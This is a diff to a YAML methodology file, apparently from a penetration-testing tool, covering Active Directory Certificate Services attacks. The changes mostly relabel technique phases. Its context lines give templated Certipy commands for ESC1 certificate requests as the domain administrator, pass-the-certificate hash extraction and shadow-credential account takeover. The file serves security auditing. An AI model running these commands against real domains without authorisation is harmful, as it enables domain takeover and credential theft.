@@ -1,5 +1,6 @@
 id: adcs
 title: Active Directory Certificate Services (AD CS & Certipy)
+kind: service
 category: ad
 description: Comprehensive methodology from Orange Cyberdefense mindmap for auditing and exploiting AD CS certificate templates (ESC1-ESC8), Shadow Credentials, and Pass-the-Certificate.
 triggers:
@@ -39,7 +40,7 @@ techniques:
       - misconfig
   - id: adcs-esc1-request
     title: ESC1 Template Request with Administrator UPN SAN
-    phase: exploitation
+    phase: foothold
     purpose: Request an enrollment certificate supplying the Domain Administrator UPN as an alternate Subject Alternative Name (SAN).
     commands:
       - cmd: certipy req -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -ca '{{CA_NAME|CORP-CA}}' -template '{{TEMPLATE|UserTemplate}}' -upn 'administrator@{{DOMAIN|corp.local}}' -dc-ip {{TARGET}}
@@ -59,7 +60,7 @@ techniques:
       - privesc
   - id: adcs-pass-the-certificate
     title: Pass-the-Certificate & NTLM Hash Extraction
-    phase: exploitation
+    phase: foothold
     purpose: Authenticate against the Domain Controller using the `.pfx` certificate to retrieve the Administrator TGT and plaintext NTLM hash.
     commands:
       - cmd: certipy auth -pfx administrator.pfx -dc-ip {{TARGET}}
@@ -79,7 +80,7 @@ techniques:
       - credential-theft
   - id: adcs-shadow-credentials
     title: Shadow Credentials Attack (msDS-KeyCredentialLink)
-    phase: exploitation
+    phase: foothold
     purpose: If you have GenericWrite/WriteProperty on a user or computer account, write shadow credentials to take over the account without changing its password.
     commands:
       - cmd: certipy shadow auto -u '{{USERNAME}}@{{DOMAIN|corp.local}}' -p '{{PASSWORD}}' -account '{{TARGET_ACCOUNT|DC$}}' -dc-ip {{TARGET}}
